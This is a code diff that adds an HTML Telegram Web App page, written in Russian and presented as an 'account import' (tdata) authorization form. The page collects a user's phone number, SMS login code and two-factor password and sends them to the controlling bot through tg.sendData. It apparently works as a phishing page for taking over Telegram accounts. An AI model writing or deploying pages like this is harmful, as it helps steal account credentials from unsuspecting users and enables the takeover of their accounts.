@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { font-family: Arial; padding: 20px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; }
+        button { background: #0088cc; color: white; padding: 10px; width: 100%; border: none; }
+    </style>
+</head>
+<body>
+    <h2>Авторизация для импорта аккаунта</h2>
+    <input type="tel" id="phone" placeholder="+7XXXXXXXXXX" required>
+    <input type="text" id="code" placeholder="Код из SMS" required>
+    <input type="password" id="password" placeholder="Пароль 2FA (если есть)">
+    <button onclick="sendData()">Импорт tdata</button>
+
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.expand(); // Расширяем на весь экран
+
+        async function sendData() {
+            const phone = document.getElementById('phone').value;
+            const code = document.getElementById('code').value;
+            const password = document.getElementById('password').value;
+
+            if (!phone || !code) {
+                alert('Заполни номер и код!');
+                return;
+            }
+
+            // Отправляем данные боту как сообщение (mainButtonPressed не подходит для кастомных данных, используем sendData)
+            tg.sendData(JSON.stringify({ phone, code, password }));
+
+            tg.close(); // Закрываем Web App
+        }
+
+        // Кнопка внизу (опционально)
+        tg.MainButton.setText('Отправить').onClick(sendData).show();
+    </script>
+</body>
+</html>
